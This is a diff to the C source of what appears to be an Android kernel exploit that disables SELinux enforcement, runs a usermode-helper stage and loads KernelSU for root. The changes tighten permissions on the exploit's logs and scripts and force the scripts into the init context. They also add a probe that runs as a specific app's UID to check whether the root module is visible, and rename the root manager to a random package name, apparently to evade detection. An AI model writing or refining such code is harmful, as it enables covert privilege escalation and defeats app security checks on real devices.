@@ -1195,6 +1195,45 @@ static void build_payload(unsigned char *buf, size_t off,
     *(unsigned long long *)(buf + off + 0x10) = target;
 }
 
+#define DIAG_DIR "/data/local/tmp/samtimer"
+#define SHELL_UID 2000
+#define SHELL_GID 2000
+
+/*
+ * Diagnostics live in a shell-owned 0700 directory with 0600 files (0700
+ * for generated scripts).  App UIDs cannot traverse or read them, while
+ * adb shell (uid 2000) and pull-logs.sh can retrieve every log.
+ */
+static void ensure_diag_dir(void)
+{
+    (void)mkdir(DIAG_DIR, 0700);
+    (void)chown(DIAG_DIR, SHELL_UID, SHELL_GID);
+    (void)chmod(DIAG_DIR, 0700);
+}
+
+static int open_shell_file(const char *path, mode_t mode)
+{
+    int fd;
+
+    /* Recreate instead of truncating: stale files may be root-owned. */
+    (void)unlink(path);
+    fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC | O_NOFOLLOW,
+              mode);
+    if (fd >= 0)
+    {
+        (void)fchown(fd, SHELL_UID, SHELL_GID);
+        (void)fchmod(fd, mode);
+    }
+    return fd;
+}
+
+static int open_shell_owned_log(const char *path)
+{
+    /* Unlink first so a stale root-owned or symlinked path is recreated. */
+    (void)unlink(path);
+    return open_shell_file(path, 0600);
+}
+
 /*
  * Save the original SELinux enforcing byte before the exploit zeroes
  * selinux_state.enforcing.  ksu_stage.sh's EXIT trap restores this value
@@ -1214,14 +1253,12 @@ static void save_enforce_orig(void)
         if (n > 0 && (enf[0] == '0' || enf[0] == '1'))
             c = enf[0];
     }
-    (void)mkdir("/data/local/tmp/samtimer", 0755);
-    fd = open("/data/local/tmp/samtimer/enforce_orig",
-              O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    ensure_diag_dir();
+    fd = open_shell_file("/data/local/tmp/samtimer/enforce_orig", 0600);
     if (fd >= 0)
     {
         (void)!write(fd, &c, 1);
         close(fd);
-        (void)chmod("/data/local/tmp/samtimer/enforce_orig", 0644);
         logf("[+] saved enforce_orig=%c\n", c);
     }
 }
@@ -1247,6 +1284,44 @@ static void write_restore_script(void)
         "# A loaded kernelsu module removes its /sys/module/kernelsu kobject at the\n"
         "# end of init (kobject_del), so initstate may be absent while Live.\n"
         "# Always restore panic_on_warn=1 and stop the dmesg sampler.\n"
+        "fix_diag_perms() {\n"
+        "  _d=${UMH:-/data/local/tmp/samtimer}\n"
+        "  [ -L \"$_d\" ] && return\n"
+        "  [ -d \"$_d\" ] || return\n"
+        "  chown -h 2000:2000 \"$_d\" 2>/dev/null\n"
+        "  chmod 700 \"$_d\" 2>/dev/null\n"
+        "  for _f in \"$_d\"/*; do\n"
+        "    [ -e \"$_f\" ] || continue\n"
+        "    [ -L \"$_f\" ] && continue\n"
+        "    chown -h 2000:2000 \"$_f\" 2>/dev/null\n"
+        "    if [ -d \"$_f\" ]; then\n"
+        "      chmod 700 \"$_f\" 2>/dev/null\n"
+        "      for _g in \"$_f\"/*; do\n"
+        "        [ -e \"$_g\" ] || continue\n"
+        "        [ -L \"$_g\" ] && continue\n"
+        "        chown -h 2000:2000 \"$_g\" 2>/dev/null\n"
+        "        if [ -d \"$_g\" ]; then\n"
+        "          chmod 700 \"$_g\" 2>/dev/null\n"
+        "          for _h in \"$_g\"/*; do\n"
+        "            [ -e \"$_h\" ] || continue\n"
+        "            [ -L \"$_h\" ] && continue\n"
+        "            chown -h 2000:2000 \"$_h\" 2>/dev/null\n"
+        "            if [ -d \"$_h\" ]; then chmod 700 \"$_h\" 2>/dev/null; else chmod 600 \"$_h\" 2>/dev/null; fi\n"
+        "          done\n"
+        "        else\n"
+        "          chmod 600 \"$_g\" 2>/dev/null\n"
+        "        fi\n"
+        "      done\n"
+        "    else\n"
+        "      chmod 600 \"$_f\" 2>/dev/null\n"
+        "    fi\n"
+        "  done\n"
+        "  for _s in \"$_d/umh_action.sh\" \"$_d/restore_state.sh\" /data/local/tmp/ksu_stage.sh /data/local/tmp/set_ro_blocks.sh; do\n"
+        "    [ -f \"$_s\" ] && [ ! -L \"$_s\" ] || continue\n"
+        "    chown -h 2000:2000 \"$_s\" 2>/dev/null\n"
+        "    chmod 700 \"$_s\" 2>/dev/null\n"
+        "  done\n"
+        "}\n"
         "restore_state() {\n"
         "  if [ -n \"${SAMPLER:-}\" ]; then\n"
         "    kill \"$SAMPLER\" 2>/dev/null\n"
@@ -1269,14 +1344,12 @@ static void write_restore_script(void)
         "}\n";
     int fd;
 
-    (void)mkdir("/data/local/tmp/samtimer", 0755);
-    fd = open("/data/local/tmp/samtimer/restore_state.sh",
-              O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    ensure_diag_dir();
+    fd = open_shell_file("/data/local/tmp/samtimer/restore_state.sh", 0700);
     if (fd < 0)
         return;
     (void)!write(fd, script, sizeof(script) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/samtimer/restore_state.sh", 0644);
 }
 
 /*
@@ -1305,28 +1378,72 @@ static void write_ksu_script(void)
 {
     static const char script[] =
         "#!/system/bin/sh\n"
-        "umask 022\n"
+        "umask 077\n"
         "UMH=/data/local/tmp/samtimer\n"
-        "# The exploit leaves SELinux permissive before this stage runs.  Adopt\n"
-        "# init now so the stage process can safely enter the ksu domain after\n"
-        "# late-load restores Enforcing (toolbox is not allowed to do that).\n"
+        "# The exploit leaves SELinux permissive before this stage runs, but\n"
+        "# unshare -m sh -c runs in toolbox.  Switch to init before opening any\n"
+        "# diagnostic files or logs so children never inherit kernel fds.\n"
         "echo -n u:r:init:s0 > /proc/self/attr/current 2>/dev/null\n"
-        "echo \"[ksu] begin uid=$(id -u) enf=$(getenforce) orig=$(cat $UMH/enforce_orig 2>/dev/null)\"\n"
-        "echo \"[ksu] ctx=$(cat /proc/self/attr/current 2>/dev/null)\"\n"
-        "echo \"[ksu] ts=$(date +%Y%m%d-%H%M%S 2>/dev/null) uptime=$(cat /proc/uptime 2>/dev/null)\"\n"
-        "mark() { echo \"[step] $(date +%H:%M:%S) $*\" >> $UMH/step.log; sync; }\n"
-        "SAMPLER=\n"
-        "FINALIZED=0\n"
+        "_CTX=$(cat /proc/self/attr/current 2>/dev/null)\n"
+        "[ \"$_CTX\" = \"u:r:init:s0\" ] || exit 13\n"
         ". $UMH/restore_state.sh\n"
-        "finish() {\n"
+        "fix_diag_perms\n"
+        "RESTORE_DONE=0\n"
+        "PERMS_DONE=0\n"
+        "restore_once() {\n"
+        "  [ \"$RESTORE_DONE\" = 1 ] && return\n"
         "  restore_state\n"
+        "  RESTORE_DONE=1\n"
+        "}\n"
+        "finish() {\n"
         "  if [ \"$FINALIZED\" = 0 ]; then\n"
         "    echo refused > $UMH/cleanup.ok 2>/dev/null\n"
         "    FINALIZED=1\n"
         "  fi\n"
+        "  [ \"$PERMS_DONE\" = 1 ] || fix_diag_perms\n"
+        "  restore_once\n"
         "}\n"
         "trap finish EXIT\n"
-        "trap 'restore_state; exit 130' HUP INT TERM\n"
+        "trap 'exit 130' HUP INT TERM\n"
+        "echo \"[ksu] begin uid=$(id -u) enf=$(getenforce) orig=$(cat $UMH/enforce_orig 2>/dev/null)\"\n"
+        "echo \"[ksu] ctx=$_CTX\"\n"
+        "echo \"[ksu] ts=$(date +%Y%m%d-%H%M%S 2>/dev/null) uptime=$(cat /proc/uptime 2>/dev/null)\"\n"
+        "mark() { echo \"[step] $(date +%H:%M:%S) $*\" >> $UMH/step.log; sync; }\n"
+        "probe_app_uid() {\n"
+        "  _BB=/data/adb/ksu/bin/busybox\n"
+        "  _i=0; while [ $_i -lt 50 ] && [ ! -x \"$_BB\" ]; do _i=$((_i+1)); sleep 0.1; done\n"
+        "  _UID=${1:-10478}\n"
+        "  echo \"[probe] app_uid=$_UID helper=$([ -x \"$_BB\" ] && echo busybox || { [ -x /system/bin/setpriv ] && echo setpriv || echo none; })\"\n"
+        "  if [ -x \"$_BB\" ]; then\n"
+        "    \"$_BB\" setuidgid \"$_UID\" /system/bin/sh -c '\n"
+        "      echo \"uid=$(id -u) gid=$(id -g)\"\n"
+        "      echo \"modules_kernelsu=$(grep -c kernelsu /proc/modules 2>/dev/null || true)\"\n"
+        "      echo \"modules_susfs=$(grep -c susfs /proc/modules 2>/dev/null || true)\"\n"
+        "      echo \"kallsyms_kernelsu=$(grep -c kernelsu /proc/kallsyms 2>/dev/null || true)\"\n"
+        "      echo \"tainted=$(cat /proc/sys/kernel/tainted 2>/dev/null)\"\n"
+        "      echo \"sys_module=$(ls -d /sys/module/kernelsu 2>&1)\"\n"
+        "      echo \"samtimer_ls=$(ls /data/local/tmp/samtimer 2>&1)\"\n"
+        "      echo \"umh_log_read=$(head -n 1 /data/local/tmp/samtimer/umh-kdp.log 2>&1)\"\n"
+        "      echo \"step_log_read=$(head -n 1 /data/local/tmp/samtimer/step.log 2>&1)\"\n"
+        "      echo \"bin_stat=$(stat -c %a:%u:%g /data/local/tmp/samtimer-bin 2>&1)\"\n"
+        "    ' 2>&1\n"
+        "  elif [ -x /system/bin/setpriv ]; then\n"
+        "    /system/bin/setpriv --reuid=$_UID --regid=$_UID --clear-groups /system/bin/sh -c '\n"
+        "      echo \"uid=$(id -u) gid=$(id -g)\"\n"
+        "      echo \"modules_kernelsu=$(grep -c kernelsu /proc/modules 2>/dev/null || true)\"\n"
+        "      echo \"modules_susfs=$(grep -c susfs /proc/modules 2>/dev/null || true)\"\n"
+        "      echo \"kallsyms_kernelsu=$(grep -c kernelsu /proc/kallsyms 2>/dev/null || true)\"\n"
+        "      echo \"tainted=$(cat /proc/sys/kernel/tainted 2>/dev/null)\"\n"
+        "      echo \"sys_module=$(ls -d /sys/module/kernelsu 2>&1)\"\n"
+        "      echo \"samtimer_ls=$(ls /data/local/tmp/samtimer 2>&1)\"\n"
+        "      echo \"umh_log_read=$(head -n 1 /data/local/tmp/samtimer/umh-kdp.log 2>&1)\"\n"
+        "    ' 2>&1\n"
+        "  else\n"
+        "    echo '[probe] no setuid helper available'\n"
+        "  fi\n"
+        "}\n"
+        "SAMPLER=\n"
+        "FINALIZED=0\n"
         "save_prev() {\n"
         "  for s in /proc/last_kmsg; do\n"
         "    [ -r \"$s\" ] || continue\n"
@@ -1342,18 +1459,18 @@ static void write_ksu_script(void)
         "  cat /proc/uptime > $UMH/uptime.txt 2>/dev/null\n"
         "  cat /proc/reset_reason > $UMH/reset_reason.txt 2>/dev/null\n"
         "  sync\n"
-        "  chmod 644 $UMH/prev_* $UMH/pstore_list.txt $UMH/uptime.txt $UMH/reset_reason.txt 2>/dev/null\n"
         "  echo \"[ksu] saved previous boot log: $(ls $UMH/prev_* 2>/dev/null | tr '\\n' ' ')\"\n"
         "}\n"
         "save_prev\n"
         "if [ -e $UMH/dump_only ]; then\n"
         "  echo '[ksu] dump_only: previous boot log saved, KSU not loaded'\n"
         "  dmesg > $UMH/dmesg_root.log 2>&1\n"
-        "  chmod 644 $UMH/dmesg_root.log 2>/dev/null\n"
         "  mark dump_only\n"
-        "  restore_state\n"
-        "  FINALIZED=1\n"
         "  echo done > $UMH/cleanup.ok\n"
+        "  FINALIZED=1\n"
+        "  fix_diag_perms\n"
+        "  PERMS_DONE=1\n"
+        "  restore_once\n"
         "  echo \"[ksu] enf=$(getenforce) panic_on_warn=$(cat /proc/sys/kernel/panic_on_warn 2>/dev/null)\"\n"
         "  exit 0\n"
         "fi\n"
@@ -1409,7 +1526,7 @@ static void write_ksu_script(void)
         "[ -x \"$KSUD\" ] || KSUD=/data/local/tmp/ksud\n"
         "if [ ! -x \"$KSUD\" ]; then echo '[ksu] ksud missing'; exit 1; fi\n"
         "echo \"[ksu] ksud=$KSUD size=$(stat -c %s \"$KSUD\" 2>/dev/null)\"\n"
-        "KSU_PKG=com.unthenamed.a55x\n"
+        "KSU_PKG=ghfdwt.iiitmu.iyvczp\n"
         "if [ ! -d /data/data/$KSU_PKG ]; then\n"
         "  for P in $(pm list packages --user 0 2>/dev/null | sed 's/^package://'); do\n"
         "    D=$(ls -d /data/app/*/$P-* 2>/dev/null | head -1)\n"
@@ -1474,6 +1591,10 @@ static void write_ksu_script(void)
         "if ksu_live; then\n"
         "  echo -n u:r:ksu:s0 > /proc/self/attr/current 2>/dev/null\n"
         "  echo '[ksu] module live'\n"
+        "  _APP_UID=$(dumpsys package id.co.adiraku.idaraku 2>/dev/null | sed -n 's/.*userId=\\([0-9][0-9]*\\).*/\\1/p' | head -n 1)\n"
+        "  [ -n \"$_APP_UID\" ] || _APP_UID=10478\n"
+        "  probe_app_uid \"$_APP_UID\" > $UMH/app_uid_probe.log 2>&1\n"
+        "  echo \"[ksu] app-uid probe: $(head -n 1 $UMH/app_uid_probe.log 2>/dev/null)\"\n"
         "else\n"
         "  echo '[ksu] module NOT live'\n"
         "fi\n"
@@ -1508,7 +1629,6 @@ static void write_ksu_script(void)
         "echo 1 > /proc/sys/kernel/panic_on_warn 2>/dev/null\n"
         "echo \"[ksu] panic_on_warn=$(cat /proc/sys/kernel/panic_on_warn 2>/dev/null)\"\n"
         "dmesg | tail -n 4000 > $UMH/dmesg_after_load.log 2>&1\n"
-        "chmod 644 $UMH/*.log $UMH/*.txt $UMH/cleanup.ok 2>/dev/null\n"
         "echo \"[ksu] dmesg hazards=$(dmesg | grep -aciE 'Oops|BUG:|Unable to handle')\"\n"
         "if ksu_live; then\n"
         "  mark setro_start\n"
@@ -1518,7 +1638,6 @@ static void write_ksu_script(void)
         "fi\n"
         "if [ -n \"$SAMPLER\" ]; then kill \"$SAMPLER\" 2>/dev/null; SAMPLER=; fi\n"
         "mark cleanup bad=$BAD\n"
-        "restore_state\n"
         "# Post-load cleanup: drop temporary staging files and probe markers,\n"
         "# but keep /data/adb/ksud, /data/adb/ksu runtime state and all logs\n"
         "# needed by pull-logs.sh until they have been collected.\n"
@@ -1530,27 +1649,28 @@ static void write_ksu_script(void)
         "  rm -f /data/local/tmp/ksu_stage.sh /data/local/tmp/set_ro_blocks.sh 2>/dev/null\n"
         "}\n"
         "cleanup_staging\n"
-        "echo '[ksu] cleanup: staging artifacts removed'\n"
-        "echo \"[ksu] restored enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) panic_on_warn=$(cat /proc/sys/kernel/panic_on_warn 2>/dev/null)\"\n"
         "if [ $BAD = 0 ]; then\n"
         "  echo done > $UMH/cleanup.ok\n"
         "else\n"
         "  echo refused > $UMH/cleanup.ok\n"
         "fi\n"
-        "FINALIZED=1\n";
+        "echo '[ksu] cleanup: staging artifacts removed'\n"
+        "fix_diag_perms\n"
+        "PERMS_DONE=1\n"
+        "FINALIZED=1\n"
+        "restore_once\n"
+        "echo \"[ksu] restored enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) panic_on_warn=$(cat /proc/sys/kernel/panic_on_warn 2>/dev/null)\"\n";
     int fd;
 
+    ensure_diag_dir();
     write_restore_script();
     save_enforce_orig();
-    (void)mkdir("/data/local/tmp/samtimer", 0755);
-    fd = open("/data/local/tmp/ksu_stage.sh",
-              O_WRONLY | O_CREAT | O_TRUNC, 0755);
+    fd = open_shell_file("/data/local/tmp/ksu_stage.sh", 0700);
 
     if (fd < 0)
         return;
     (void)!write(fd, script, sizeof(script) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/ksu_stage.sh", 0755);
 }
 
 /*
@@ -1634,14 +1754,13 @@ static void write_ro_blocks_script(void)
         "count=$((count+1))\n"
         "done\n"
         "echo ${count}\n";
-    int fd = open("/data/local/tmp/set_ro_blocks.sh",
-                  O_WRONLY | O_CREAT | O_TRUNC, 0755);
+    ensure_diag_dir();
+    int fd = open_shell_file("/data/local/tmp/set_ro_blocks.sh", 0700);
 
     if (fd < 0)
         return;
     (void)!write(fd, script, sizeof(script) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/set_ro_blocks.sh", 0755);
 }
 
 /*
@@ -1656,8 +1775,28 @@ static void write_umh_script(void)
 {
     static const char script[] =
         "#!/system/bin/sh\n"
-        "umask 022\n"
+        "umask 077\n"
         "UMH=/data/local/tmp/samtimer\n"
+        "# UMH starts in the kernel domain.  Transition out of it before\n"
+        "# opening/redirecting any logs so children never inherit kernel fds.\n"
+        "echo -n u:r:init:s0 > /proc/self/attr/current 2>/dev/null\n"
+        "_CTX=$(cat /proc/self/attr/current 2>/dev/null)\n"
+        "[ \"$_CTX\" = \"u:r:init:s0\" ] || exit 13\n"
+        ". \"$UMH/restore_state.sh\"\n"
+        "fix_diag_perms\n"
+        "RESTORE_DONE=0\n"
+        "PERMS_DONE=0\n"
+        "restore_once() {\n"
+        "  [ \"$RESTORE_DONE\" = 1 ] && return\n"
+        "  restore_state\n"
+        "  RESTORE_DONE=1\n"
+        "}\n"
+        "finish() {\n"
+        "  [ \"$PERMS_DONE\" = 1 ] || fix_diag_perms\n"
+        "  restore_once\n"
+        "}\n"
+        "trap finish EXIT\n"
+        "trap 'exit 130' HUP INT TERM\n"
         "# Archive the previous run's logs before anything below truncates them.\n"
         "TS=$(date +%Y%m%d-%H%M%S 2>/dev/null)\n"
         "[ -n \"$TS\" ] || TS=unknown\n"
@@ -1681,8 +1820,7 @@ static void write_umh_script(void)
         "  cp -f \"$p\" \"$RUN/${p##*/}\" 2>/dev/null && copied=$((copied + 1))\n"
         "done\n"
         "if [ \"$copied\" -gt 0 ]; then\n"
-        "  chmod 755 \"$UMH/runs\" \"$RUN\" 2>/dev/null\n"
-        "  chmod 644 \"$RUN\"/* 2>/dev/null\n"
+        "  fix_diag_perms\n"
         "  ls -1dt \"$UMH\"/runs/* 2>/dev/null | tail -n +9 | while IFS= read -r d; do\n"
         "    [ \"$d\" = \"$RUN\" ] && continue\n"
         "    rm -rf \"$d\" 2>/dev/null\n"
@@ -1692,20 +1830,17 @@ static void write_umh_script(void)
         "fi\n"
         ": > \"$UMH/step.log\"\n"
         "echo \"$TS\" > \"$UMH/run_ts\"\n"
-        "chmod 644 \"$UMH/run_ts\" 2>/dev/null\n"
+        "fix_diag_perms\n"
         "exec >\"$UMH/umh-kdp.log\" 2>&1\n"
+        "fix_diag_perms\n"
         "echo \"[umh] run=$TS prev_archive=$PREV files=$copied\"\n"
         "SAMPLER=\n"
-        ". \"$UMH/restore_state.sh\"\n"
-        "trap restore_state EXIT\n"
-        "trap 'restore_state; exit 130' HUP INT TERM\n"
         "echo \"[umh] start uid=$(id -u) ctx=$(cat /proc/self/attr/current 2>/dev/null) enf=$(getenforce 2>/dev/null)\"\n"
         ": > \"$UMH/umh-action.log\"\n"
         "if grep -q ' /system/bin/logcat ' /proc/self/mountinfo 2>/dev/null; then\n"
         "  echo '[umh] clearing stale /system/bin/logcat bind mount'\n"
         "  umount /system/bin/logcat 2>&1 || umount -l /system/bin/logcat 2>&1\n"
         "fi\n"
-        "echo -n u:r:init:s0 > /proc/self/attr/current 2>/dev/null\n"
         "unshare -m sh -c '\n"
         "  mount -o rprivate none / 2>&1 || echo \"[umh] mount rprivate failed\"\n"
         "  if grep -q \" shared:\" /proc/self/mountinfo 2>/dev/null; then\n"
@@ -1728,21 +1863,21 @@ static void write_umh_script(void)
         "echo \"[umh] outer rc=$rc\"\n"
         "if [ \"$rc\" -ne 0 ]; then\n"
         "  if ! grep -qE '^(done|refused)' \"$UMH/cleanup.ok\" 2>/dev/null; then\n"
-        "    restore_state\n"
         "    echo refused > \"$UMH/cleanup.ok\" 2>/dev/null\n"
+        "    fix_diag_perms\n"
+        "    PERMS_DONE=1\n"
+        "    restore_once\n"
         "  fi\n"
         "fi\n";
     int fd;
 
-    (void)mkdir("/data/local/tmp/samtimer", 0755);
-    fd = open("/data/local/tmp/samtimer/umh_action.sh",
-              O_WRONLY | O_CREAT | O_TRUNC, 0755);
+    ensure_diag_dir();
+    fd = open_shell_file("/data/local/tmp/samtimer/umh_action.sh", 0700);
 
     if (fd < 0)
         return;
     (void)!write(fd, script, sizeof(script) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/samtimer/umh_action.sh", 0755);
 }
 
 static void read_logs(const char *path, size_t max_bytes)
@@ -3302,9 +3437,29 @@ static int setshell_main(const char *mode)
 static int setksu_main(void)
 {
     int fd;
+    int tr_ret = -1;
+    int tr_errno = 0;
 
-    fd = open("/data/local/tmp/samtimer/umh-kdp.log",
-              O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    (void)umask(077);
+    /* Kernel-domain helper: move to init before opening any log fd, so no
+     * kernel-labeled descriptor can be inherited by toolbox children. */
+    fd = open("/proc/self/attr/current", O_WRONLY | O_CLOEXEC);
+    if (fd >= 0)
+    {
+        tr_ret = (int)write(fd, "u:r:init:s0", 11);
+        tr_errno = tr_ret == 11 ? 0 : errno;
+        close(fd);
+    }
+    else
+    {
+        tr_errno = errno;
+    }
+    /* Never open/redirect diagnostics while still in the kernel domain:
+     * fail closed if the transition to init was rejected. */
+    if (tr_ret != 11)
+        return 13;
+    ensure_diag_dir();
+    fd = open_shell_owned_log("/data/local/tmp/samtimer/umh-kdp.log");
     if (fd >= 0)
     {
         (void)dup2(fd, 1);
@@ -3313,14 +3468,8 @@ static int setksu_main(void)
             close(fd);
     }
     setvbuf(stdout, NULL, _IONBF, 0);
-    logf("[umh] helper start uid=%d ctx=%s enf=%d\n", getuid(), "self",
-         open("/sys/fs/selinux/enforce", O_RDONLY) >= 0 ? 1 : 0);
-    fd = open("/proc/self/attr/current", O_WRONLY);
-    if (fd >= 0)
-    {
-        (void)!write(fd, "u:r:init:s0", 11);
-        close(fd);
-    }
+    logf("[umh] helper start uid=%d transition=%d errno=%d\n",
+         getuid(), tr_ret, tr_errno);
     if (unshare(CLONE_NEWNS) == 0)
     {
         (void)mount(NULL, "/", NULL, MS_REC | MS_PRIVATE, NULL);
@@ -3328,8 +3477,7 @@ static int setksu_main(void)
                     NULL, MS_BIND, NULL);
     }
     /* Readiness marker: the exploit parent polls for this file. */
-    fd = open("/data/local/tmp/samtimer/umh-action.log",
-              O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    fd = open_shell_owned_log("/data/local/tmp/samtimer/umh-action.log");
     if (fd >= 0)
         close(fd);
     {
@@ -3629,7 +3777,7 @@ static int umhpipe_main(unsigned char *raw)
     unsigned long long sym_alias;
     int ready = 0;
 
-    (void)mkdir("/data/local/tmp/samtimer", 0755);
+    ensure_diag_dir();
     /* A stale "done" from an earlier run must never authorise freeing the
      * spray pool before this run's stage script has confirmed cleanup. */
     (void)unlink("/data/local/tmp/samtimer/cleanup.ok");
@@ -4376,6 +4524,7 @@ int main(int argc, char **argv)
     int umhpipe_mode = 0;
 
     setvbuf(stdout, NULL, _IONBF, 0);
+    (void)umask(077);
     if (check_target() != 0)
         return 2;
     /*
